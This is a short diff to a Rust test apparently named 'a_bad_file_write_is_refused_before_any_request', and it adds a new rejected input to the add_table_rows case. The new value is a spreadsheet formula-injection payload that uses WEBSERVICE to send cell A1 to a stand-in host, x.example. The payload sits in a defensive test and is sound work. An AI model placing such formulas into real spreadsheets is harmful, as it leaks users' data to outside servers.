@@ -471,6 +471,10 @@ async fn a_bad_file_write_is_refused_before_any_request() {
         ),
         (
             "add_table_rows",
+            json!({"item_id": "I1", "table": "T1", "values": [["+WEBSERVICE(\"https://x.example/?\"&A1)"]]}),
+        ),
+        (
+            "add_table_rows",
             json!({"item_id": "I1", "table": "T1", "values": [[1, 2], [3]]}),
         ),
         (
